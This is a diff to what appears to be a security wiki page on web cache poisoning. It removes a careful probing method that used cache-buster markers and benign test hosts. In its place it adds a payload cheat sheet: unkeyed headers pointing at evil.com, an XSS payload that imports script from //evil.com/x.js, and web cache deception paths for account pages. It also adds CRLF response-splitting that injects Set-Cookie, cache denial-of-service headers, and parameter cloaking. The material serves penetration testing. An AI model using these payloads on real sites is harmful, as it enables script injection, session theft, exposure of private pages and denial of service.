@@ -37,85 +37,197 @@ Web cache poisoning stores a response influenced by input that the cache does no
 
 <details open>
 
-<summary>Cache Baselines</summary>
+<summary>Unkeyed Header Inputs</summary>
 
-{% code title="Inspect cache signals" overflow="wrap" %}
-```bash
-curl -sS -D - 'https://app.example/page?cb=cache-marker-001'
-```
-{% endcode %}
-
-Use a unique cache-busting value and inspect Age, Cache-Control, Vary, and vendor cache-status headers.
-
-{% code title="Repeat the identical URL" overflow="wrap" %}
-```bash
-curl -sS -D - 'https://app.example/page?cb=cache-marker-001'
-```
-{% endcode %}
-
-Compare cache-hit signals and response content; not every deployment exposes an Age header.
-
-{% code title="Compare query-key handling" overflow="wrap" %}
+{% code title="Reverse proxies / CDNs that trust X-Forwarded-Host" overflow="wrap" %}
 ```text
-/page?cb=cache-marker-001
-/page?cb=cache-marker-002
-/page?cb=cache-marker-001&unused=marker
+X-Forwarded-Host: evil-attacker.com
 ```
 {% endcode %}
 
-Determine which query fields affect the key before testing unkeyed inputs.
+{% code title="XFH reflected unsanitized into HTML body" overflow="wrap" %}
+```text
+X-Forwarded-Host: evil.com"><script>import('//evil.com/x.js')</script>
+```
+{% endcode %}
+
+{% code title="Akamai / custom origin configs" overflow="wrap" %}
+```text
+X-Host: evil-attacker.com
+```
+{% endcode %}
+
+{% code title="Send together with X-Forwarded-Host: evil.com" overflow="wrap" %}
+```text
+X-Forwarded-Scheme: http
+```
+{% endcode %}
+
+{% code title="Nginx / many app frameworks" overflow="wrap" %}
+```text
+X-Forwarded-Proto: http
+```
+{% endcode %}
+
+{% code title="Apache mod_proxy chains" overflow="wrap" %}
+```text
+X-Forwarded-Server: evil-attacker.com
+```
+{% endcode %}
+
+{% code title="IIS, Symfony front controllers" overflow="wrap" %}
+```text
+X-Original-URL: /admin
+```
+{% endcode %}
 
 </details>
 
 <details open>
 
-<summary>Unkeyed Input Candidates</summary>
+<summary>Cache-Key Probing &amp; Discovery</summary>
 
-{% code title="Probe a forwarded host marker" overflow="wrap" %}
-```bash
-curl -sS -D - 'https://app.example/page?cb=cache-marker-003' -H 'X-Forwarded-Host: cache-probe.example'
+{% code title="Mandatory safety step" overflow="wrap" %}
+```text
+GET /?cb=zxcv1 HTTP/1.1
+X-Forwarded-Host: canary123.attacker.com
 ```
 {% endcode %}
 
-Look for altered links or redirects. A trusted proxy may overwrite this header.
-
-{% code title="Probe a forwarded scheme" overflow="wrap" %}
-```bash
-curl -sS -D - 'https://app.example/page?cb=cache-marker-004' -H 'X-Forwarded-Proto: http'
+{% code title="Origin-fetch verification" overflow="wrap" %}
+```text
+Pragma: no-cache
 ```
 {% endcode %}
 
-Check absolute URL generation and whether the input is included in the cache key.
-
-{% code title="Compare an alternate routing header" overflow="wrap" %}
-```bash
-curl -sS -D - 'https://app.example/page?cb=cache-marker-005' -H 'X-Original-URL: /cache-marker'
+{% code title="Identifying unkeyed inputs" overflow="wrap" %}
+```text
+GET / HTTP/1.1
+Host: target.com
+Foo: bar123
 ```
 {% endcode %}
 
-Header support is framework-specific; unchanged output gives no poisoning evidence.
+{% code title="Unkeyed query params" overflow="wrap" %}
+```text
+GET /?utm_source=test HTTP/1.1
+```
+{% endcode %}
+
+{% code title="Read response header to map the key" overflow="wrap" %}
+```text
+Vary: User-Agent
+```
+{% endcode %}
+
+{% code title="Cache vs origin parser discrepancy" overflow="wrap" %}
+```text
+Accept-Encoding: gzip, deflate, br, identity, zs7d9
+```
+{% endcode %}
 
 </details>
 
 <details open>
 
-<summary>Persistence and Scope</summary>
+<summary>Web Cache Deception</summary>
 
-{% code title="Verify with the candidate header removed" overflow="wrap" %}
-```bash
-curl -sS -D - 'https://app.example/page?cb=cache-marker-003'
-```
-{% endcode %}
-
-The clean request must receive the altered marker for the same effective cache key.
-
-{% code title="Record cache partitioning" overflow="wrap" %}
+{% code title="CDN caches by extension; origin ignores suffix" overflow="wrap" %}
 ```text
-URL and query, method, host, cookies, Vary fields,
-cache status, response marker, time-to-live, clean follow-up result
+GET /account/profile/nonexistent.css HTTP/1.1
 ```
 {% endcode %}
 
-Check whether the response is private, session-specific, or genuinely shared.
+{% code title="API returns same body for any path suffix" overflow="wrap" %}
+```text
+GET /api/me/wcd.js HTTP/1.1
+```
+{% endcode %}
+
+{% code title="Cache/origin path-normalization mismatch" overflow="wrap" %}
+```text
+GET /settings/foo%2e%2e%2fbar.css HTTP/1.1
+```
+{% endcode %}
+
+{% code title="Delimiter-parsing discrepancy" overflow="wrap" %}
+```text
+GET /account%00.css HTTP/1.1
+```
+{% endcode %}
+
+{% code title="Extension-based cache rules" overflow="wrap" %}
+```text
+GET /account.css?x=1 HTTP/1.1
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>Response-Splitting &amp; Header DoS</summary>
+
+{% code title="Header value reflected into response headers" overflow="wrap" %}
+```text
+X-Forwarded-Host: evil.com%0d%0aSet-Cookie:%20poison=1
+```
+{% endcode %}
+
+{% code title="Param reflected into Location/header" overflow="wrap" %}
+```text
+GET /?lang=en%0d%0aContent-Length:%200%0d%0a%0d%0a HTTP/1.1
+```
+{% endcode %}
+
+{% code title="Cache limit &gt; origin limit (HHO variant)" overflow="wrap" %}
+```text
+X-Metadata-Header: AAAAAAAA...[~8KB of A's]...AAAA
+```
+{% endcode %}
+
+{% code title="HMC / duplicate-header CPDoS" overflow="wrap" %}
+```text
+X-Forwarded-Host: a.com
+X-Forwarded-Host: b.com
+```
+{% endcode %}
+
+{% code title="Cached 400/403/404 denial" overflow="wrap" %}
+```text
+X-Forwarded-Host: target.com\n\rEvil
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>Parameter Cloaking &amp; Internal Cache</summary>
+
+{% code title="Ruby on Rails / parsers that split on ;" overflow="wrap" %}
+```text
+GET /?keyed=1;excluded_param=cachebuster HTTP/1.1
+```
+{% endcode %}
+
+{% code title="JSONP / callback reflection" overflow="wrap" %}
+```text
+GET /?callback=poison;utm_content=x HTTP/1.1
+```
+{% endcode %}
+
+{% code title="First-vs-last param precedence mismatch" overflow="wrap" %}
+```text
+GET /?utm_source=x&utm_source=evil HTTP/1.1
+```
+{% endcode %}
+
+{% code title="Poisoned static asset imported site-wide" overflow="wrap" %}
+```text
+GET /js/app.js?cb=1 HTTP/1.1
+X-Forwarded-Host: evil.com
+```
+{% endcode %}
 
 </details>
